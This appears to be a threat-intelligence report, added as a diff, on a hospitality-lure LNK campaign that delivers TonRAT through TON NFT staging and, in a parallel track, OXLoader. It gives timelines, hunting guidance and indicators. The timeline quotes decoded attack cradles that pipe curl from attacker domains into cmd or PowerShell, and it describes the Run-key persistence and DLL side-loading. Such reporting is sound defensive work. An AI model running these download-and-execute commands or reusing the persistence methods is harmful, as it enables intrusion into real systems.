@@ -1,0 +1,75 @@
+2026-12-07 (MONDAY): Hospitality-Themed LNK Campaign Delivers TonRAT via Fileless TON NFT Staging and Shares Builder with Parallel OXLoader Track
+
+AUTHORS:
+
+- Vlad Shteinberh, Guy Singer, Gabriel Sestieri
+
+REFERENCES:
+
+- ENKI WhiteHat, "Analysis of TonRAT Malware Distributed to Travel Agencies" (2026-10-30):
+  -- hxxps[:]//www[.]enki[.]co[.]kr/en/media-center/blog/analysis-of-tonrat-malware-distributed-to-travel-agencies
+
+NOTES:
+
+- Hospitality LNK campaign ran Nov. 8 – Dec. 7, 2026 (endpoint activity to Dec. 4).
+- Used photo/video ZIP archives via hijacked vendor threads and booking lures.
+- Track 1 (TonRAT / TONResolver) evolved past Oct. 2026 PowerShell BigInt LNKs.
+- Replaces on-disk scripts with delayed-expansion cmd[.]exe cradles and curl pipes.
+- Later cradles also obfuscate curl and cmd[.]exe binary names inside variables.
+- Stages portable Node.js and fetches Stage-3 JS from a TON NFT description.
+- Uses tonapi[.]io to pull NFT metadata and runs JS in memory via dynamic eval.
+- Sets Run key "OneDrive " (trailing space) and GUID USER_ID in process[.]env.
+- Beacons over HTTPS/443 to polabghyu56[.]shop after setting persistence.
+- Track 2 (OXLoader / Sabsik) shares the LNK builder and archive naming pattern.
+- Stages a renamed signed text editor with opengl32sw[.]dll for DLL side-loading.
+- Distinct hosting and payloads point to parallel tracks, not one operator.
+- Legitimate tools and services (tonapi[.]io, Node.js, editor) are safe alone.
+
+DETAILS:
+
+- Track 1 (TonRAT — Observed 2026-12-02 UTC):
+  -- 11:49:16: Victim opens images_20261202_095540.zip and runs IMG_20261201_212247.png.lnk.
+  -- Paired with decoy VID_20261202_023337.mp4 inside the downloaded archive.
+  -- 11:49:20: LNK spawns cmd[.]exe /v /c with obfuscated vars and URL.
+  -- Decoded cradle runs curl -L "customer-service-id11226[.]com" | cmd /v.
+  -- 11:49:21 - 11:49:22: Hidden cmd[.]exe checks GUID 9045b3ab-cb45-495e-acca-eebe4c128a46.
+  -- Downloads portable Node.js via curl[.]exe to node[.]zip and extracts with tar[.]exe.
+  -- 11:49:32 - 11:49:39: node[.]exe pulls TON NFT 0:6603f638... via tonapi[.]io.
+  -- Runs NFT metadata description in memory via dynamic eval; sets "OneDrive " Run key.
+  -- Spawns detached node[.]exe -e with process[.]env[.]USER_ID set to TonRAT GUID.
+  -- Establishes HTTPS/443 C2 sessions to polabghyu56[.]shop after persistence.
+  -- 2026-12-04 variant: Hijacked vendor email delivers images_20261125_161455.zip.
+  -- LNK runs 33-var cradle decoding to curl -L "account-customer-serviceid14988[.]com" | cmd /v.
+- Track 2 (OXLoader — Observed 2026-11-29 to 2026-12-01 UTC):
+  -- Shared cradle targets cslichen[.]com (?e=q, ?e=r) and accounts-customersseriid17060285[.]com (?e=q).
+  -- Stage 2 pipes curl into PowerShell and creates a temp folder under %TEMP%.
+  -- Stages a renamed signed text editor with opengl32sw[.]dll for DLL side-loading.
+  -- Adds HKCU Run persistence alongside the staged side-loading files.
+- Defenders can look for:
+  -- cmd[.]exe /v /c lines piping curl into cmd /v, including obfuscated command vars.
+  -- Portable Node.js under %LOCALAPPDATA%\Nodejs\node[.]exe querying tonapi[.]io/v2/nfts/.
+  -- Run key named "OneDrive " (trailing space) or detached node[.]exe -e loops.
+  -- %TEMP%\*upd*\ or %LOCALAPPDATA%\*upd*\ folders with renamed editor and opengl32sw[.]dll.
+
+INDICATORS:
+
+- 46ff4ae57c826c7a374ab2c172c61191ff6e54a045df741cdd15f3c1fba11e4c - images_20261125_161455.zip (Track 1)
+- dc9f38c05c4359a065af1031e6d43e767342664fdbf05fdfb173ab07e50817ec - IMG_20261125_113437.png.lnk (Track 1)
+- 8ef2ee5e786f47c38874a2cf1b7f7f58d8272a174fc58bc3740cbb1ac1a5bf98 - images_20261202_095540.zip (Track 1)
+- 317365600a2c3bccc010ac067d5f2cfe6a15b451d7d0dc2d5cfd131db8d35382 - IMG_20261201_212247.png.lnk (Track 1)
+- 94a2a1a66ad2dbcb0b67ec9723b2550dadc320f870fc0848434a657c8f6a9a1d - images_20261124_170837.zip (Track 1)
+- 42de140cdef621d5e75e433d91e28816bc464de78abf2d91bb1a3a56e5be9bfd - IMG_20261126_171752.png.lnk (Track 2)
+- aa714406aefdb3d7dc554d4553128125a299f70bd05b69816b9e0a342f38ca33 - opengl32sw[.]dll (Track 2 OXLoader/Sabsik)
+- account-customer-serviceid14988[.]com - Track 1 Stage-1 downloader domain
+- account-customer-serviceid17259[.]com - Track 1 Stage-1 downloader domain
+- customer-service-id11226[.]com - Track 1 Stage-1 downloader domain
+- hxxps[:]//tonapi[.]io/v2/nfts/0:6603f638f28bbdc0f2a6dbc1159f4b514eefd68df0483a62f8c84a12ed17798d - Track 1 TON NFT metadata description
+- polabghyu56[.]shop - Track 1 Stage-3 C2 domain (HTTPS/443)
+- cslichen[.]com - Track 2 Stage-1/2 host (?e=q, ?e=r)
+- accounts-customersseriid17060285[.]com - Track 2 Stage-1/2 host (?e=q)
+- account-customer-serviceid9126809[.]com - Related staging domain
+- account-customer-serviceid117689[.]com - Related staging domain
+- account-customer-serviceid182689[.]com - Related staging domain
+- 9045b3ab-cb45-495e-acca-eebe4c128a46 - TonRAT campaign GUID / USER_ID
+- HKCU\...\Windows\CurrentVersion\Run\OneDrive  - TonRAT persistence value (trailing space)
+- %LOCALAPPDATA%\Nodejs\node[.]exe - Portable Node.js execution path
